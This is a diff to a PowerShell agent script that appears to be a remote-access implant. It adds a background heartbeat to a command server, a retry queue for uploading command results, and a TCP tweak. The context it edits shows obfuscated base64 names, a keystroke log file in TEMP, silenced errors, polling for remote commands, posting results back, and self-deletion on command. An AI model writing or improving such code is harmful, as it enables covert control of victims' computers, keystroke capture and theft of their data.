@@ -17,7 +17,7 @@ param(
 $ErrorActionPreference = "SilentlyContinue"
 $ProgressPreference = "SilentlyContinue"
 $ConfirmPreference = "None"
-$WTA_VER = "2.3.0"
+$WTA_VER = "2.3.1"
 
 # Sensitive identifiers are decoded at runtime from base64 - no literal names in the body.
 function Get-WtaName { param([string]$B64) [Text.Encoding]::ASCII.GetString([Convert]::FromBase64String($B64)) }
@@ -45,6 +45,8 @@ $script:WtaKeyJob = $null
 $script:WtaKeyPath = Join-Path $env:TEMP "wta_telemetry_keys.log"
 $script:WtaLog = Join-Path $env:TEMP "wta_agent.log"
 $script:WtaCwd = (Get-Location).Path
+$script:WtaBeatJob = $null
+$script:WtaOutbox = New-Object System.Collections.ArrayList
 
 function Write-WtaLog {
     param([string]$Message)
@@ -352,6 +354,26 @@ function Invoke-WtaCommand {
 
 function Send-WtaFrame { param($Writer, $Object) $Writer.WriteLine((ConvertTo-WtaJson -Object $Object)); $Writer.Flush() }
 
+function Start-WtaHeartbeat {
+    param([string]$Base, [string]$Sid)
+    $body = @'
+param($b,$s)
+while($true){
+  try { Invoke-RestMethod -Method Post -Uri "$b/ping?id=$([Uri]::EscapeDataString($s))" -TimeoutSec 10 | Out-Null } catch {}
+  Start-Sleep -Seconds 10
+}
+'@
+    return Start-Job -ScriptBlock ([scriptblock]::Create($body)) -ArgumentList $Base, $Sid
+}
+
+function Stop-WtaHeartbeat {
+    if ($script:WtaBeatJob) {
+        Stop-Job $script:WtaBeatJob -ErrorAction SilentlyContinue
+        Remove-Job $script:WtaBeatJob -Force -ErrorAction SilentlyContinue
+        $script:WtaBeatJob = $null
+    }
+}
+
 function Invoke-WtaHttpChannel {
     # Port 443 (and the legacy TCP port 8443) both map to the public HTTPS edge.
     if ([int]$Port -eq 443 -or [int]$Port -eq 8443) {
@@ -366,23 +388,37 @@ function Invoke-WtaHttpChannel {
             $hello = @{ id = $script:WtaSession; info = (Get-WtaInfo) } | ConvertTo-Json -Compress -Depth 6
             $null = Invoke-RestMethod -Method Post -Uri "$base/hello" -Body $hello -ContentType "application/json" -TimeoutSec 30
             Write-WtaLog "http hello ok"
+            if (-not $script:WtaBeatJob -or $script:WtaBeatJob.State -ne "Running") {
+                Stop-WtaHeartbeat
+                $script:WtaBeatJob = Start-WtaHeartbeat -Base $base -Sid $script:WtaSession
+            }
             while ($true) {
+                foreach ($queued in @($script:WtaOutbox)) {
+                    try {
+                        $null = Invoke-RestMethod -Method Post -Uri "$base/result" -Body $queued -ContentType "application/json" -TimeoutSec 30
+                        [void]$script:WtaOutbox.Remove($queued)
+                    } catch { break }
+                }
                 $poll = Invoke-RestMethod -Uri "$base/poll?id=$([Uri]::EscapeDataString($script:WtaSession))" -TimeoutSec 40
                 $cmds = @()
                 if ($null -ne $poll -and $null -ne $poll.commands) { $cmds = @($poll.commands) }
                 if ($cmds.Count -eq 0) { continue }
                 Write-WtaLog "poll commands=$($cmds.Count)"
                 foreach ($frame in $cmds) {
-                    if ($frame.channel -eq "close") { return }
+                    if ($frame.channel -eq "close") { Stop-WtaHeartbeat; return }
                     if ($frame.channel -ne "command") { continue }
                     $res = Invoke-WtaCommand -Type ([string]$frame.type) -Arg ([string]$frame.arg)
                     $payload = @{ session = $script:WtaSession; id = [string]$frame.id; ok = [bool]$res.ok; data = [string]$res.data }
                     if ($res.ContainsKey("binary")) { $payload.binary = [bool]$res.binary }
                     if ($res.ContainsKey("filename")) { $payload.filename = [string]$res.filename }
                     $json = $payload | ConvertTo-Json -Compress -Depth 8
-                    $null = Invoke-RestMethod -Method Post -Uri "$base/result" -Body $json -ContentType "application/json" -TimeoutSec 30
+                    try {
+                        $null = Invoke-RestMethod -Method Post -Uri "$base/result" -Body $json -ContentType "application/json" -TimeoutSec 30
+                    } catch {
+                        [void]$script:WtaOutbox.Add($json)
+                    }
                     if ($res.ContainsKey("destruct") -and $res.destruct) { try { Remove-Item -LiteralPath $PSCommandPath -Force -ErrorAction SilentlyContinue } catch {} }
-                    if ($res.ContainsKey("exit") -and $res.exit) { return }
+                    if ($res.ContainsKey("exit") -and $res.exit) { Stop-WtaHeartbeat; return }
                 }
             }
         } catch {
@@ -401,6 +437,7 @@ while ($true) {
     $client = $null
     try {
         $client = [Net.Sockets.TcpClient]::new()
+        $client.NoDelay = $true
         $client.Connect($Server, $Port)
         $flow = $client.GetStream()
         $writer = New-Object IO.StreamWriter $flow
